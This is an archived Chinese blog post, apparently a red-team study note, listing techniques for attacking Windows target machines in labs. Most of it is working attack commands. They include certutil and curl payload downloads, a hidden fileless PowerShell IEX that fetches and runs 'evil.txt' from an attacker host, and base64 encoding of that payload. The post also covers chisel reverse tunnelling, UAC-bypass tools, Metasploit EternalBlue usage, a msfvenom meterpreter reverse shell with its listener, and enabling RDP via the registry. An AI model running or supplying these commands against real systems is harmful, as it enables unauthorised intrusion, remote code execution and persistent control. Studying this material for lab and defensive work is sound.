@@ -1,0 +1,188 @@
+---
+title: windows靶机技巧
+author: the0n3
+blog_name: the0n3
+blog_url: https://the0n3.top/
+source_url: https://the0n3.top/pages/windown
+published_at: '2027-01-02'
+archived_at: '2027-01-02'
+category: 02-redteam-intranet
+tags: []
+summary: 下载远程文件 curl（win10及以上cmd中，powershell中curl实际为Invoke-WebRequest的别名） curl -o a.exe http://192.168.20.10/a.exe certutil
+  下载远程文件到指定目录，默认下载到当前目录，类似wget certutil -urlcac...
+license: 版权归原作者所有
+content_hash: sha256:97343cbe068323627acd3ba2872c116affff78661863f87f0fc947a7212cdbe3
+---
+
+> **原文标题**：windows靶机技巧
+> **作者 / 博客**：the0n3（[the0n3](https://the0n3.top/)）
+> **原文链接**：<https://the0n3.top/pages/windown>
+> **发布日期**：2027-01-02 ｜ **归档日期**：2027-01-02
+> **版权声明**：本文归档仅用于网络安全技术学习与防原链接失效备份，版权归原作者所有。如原作者不希望被收录，请提交 Issue，我们将第一时间移除。
+
+---
+
+发布于: 2026-07-14 16:20
+· 更新于: 2026-11-23 19:58
+
+## 下载远程文件
+
+curl（win10及以上cmd中，powershell中curl实际为Invoke-WebRequest的别名）
+
+```cmd
+curl -o a.exe http://192.168.20.10/a.exe
+```
+
+certutil 下载远程文件到指定目录，默认下载到当前目录，类似wget
+
+```cmd
+certutil -urlcache -split -f http://192.168.20.10/a.exe a.exe
+```
+
+PowerShell
+
+```cmd
+powershell (new-object System.Net.WebClient).DownloadFile('http://192.168.1.1/a.exe','a.exe')
+```
+
+powershell 无文件落地，通过远程http请求内容，在内存里直接执行
+
+```cmd
+powershell -nop -w hidden -c "IEX ((new-object net.webclient).downloadstring('http://192.168.1.1/evil.txt'))"
+```
+
+编码payload
+
+```powershell
+$command = "IEX ((New-Object Net.WebClient).DownloadString('http://192.168.1.1/evil.txt'))"
+$bytes = [System.Text.Encoding]::Unicode.GetBytes($command)
+$encoded = [Convert]::ToBase64String($bytes)
+Write-Output $encoded
+```
+
+解码并执行
+
+```powershell
+powershell -nop -w hidden -EncodedCommand <上面输出的base64>
+```
+
+## 反弹shell生成
+
+反弹shell生成器：
+
+<https://www.revshells.com/>
+
+[Github项目](https://github.com/0dayCTF/reverse-shell-generator)
+
+## 流量代理
+
+内网穿透、流量转发
+
+<https://github.com/jpillora/chisel>
+
+示例：
+
+windows靶机，把监听在本地的80端口转发到kali攻击机的8080端口
+
+```cmd
+:: 将靶机本地 80 端口映射到攻击机 8080 端口
+.\chisel.exe client 192.168.56.111:9000 R:8080:127.0.0.1:80
+```
+
+kali攻击机
+
+```bash
+chisel server --reverse --port 9000
+```
+
+## bypassuac
+
+拿到管理员组用户后，涉及权限提升时，需要绕过UAC（User Account Control，用户帐户控制），可以使用bypassuac工具
+
+```cmd
+whoami /groups
+```
+
+示例，当前用户属于Administrators组
+
+```
+PS C:\> whoami /groups
+
+组信息
+-----------------
+
+组名                                   类型   SID          属性
+====================================== ====== ============ ==============================
+Everyone                               已知组 S-1-1-0      必需的组, 启用于默认, 启用的组
+NT AUTHORITY\本地帐户和管理员组成员    已知组 S-1-5-114    只用于拒绝的组
+BUILTIN\Administrators                 别名   S-1-5-32-544 只用于拒绝的组
+```
+
+可以使用 msf 自带的 bypassuac 模块，很多 excellent 等级的模块仍然可用
+
+```bash
+msfconsole
+search bypassuac
+```
+
+Github也有类似的项目，没有提供预编译 exe，需要自行使用 Visual Studio 编译
+
+[UAC bypass for x64 Windows 7 - 11](https://github.com/hackerhouse-opensource/iscsicpl_bypassUAC)
+
+[UACME](https://github.com/hfiref0x/UACME)
+
+## msf 操作
+
+搜索模块
+
+```bash
+search ms17_010
+```
+
+使用模块名或模块id
+
+```bash
+use exploit/windows/smb/ms17_010_eternalblue
+```
+
+查看模块选项，补充yes必填项
+
+```bash
+show options
+```
+
+msf 生成反弹shell payload
+
+```bash
+msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=192.168.56.111 LPORT=4444 -f exe -o a.exe
+```
+
+msf 监听
+
+```bash
+msfconsole
+use exploit/multi/handler
+set payload windows/x64/meterpreter/reverse_tcp
+set LHOST 192.168.56.111
+set LPORT 4444
+run
+```
+
+cmd启用远程桌面连接（RDP）
+
+```cmd
+reg add "HKLM\SYSTEM\CurrentControlSet\Control\Terminal Server" /v fDenyTSConnections /t REG_DWORD /d 0 /f
+```
+
+msf启用rdp模块
+
+```bash
+use post/windows/manage/enable_rdp
+set SESSION 1
+run
+```
+
+分类:
+[Windows](/categories/Windows/)
+
+推荐阅读
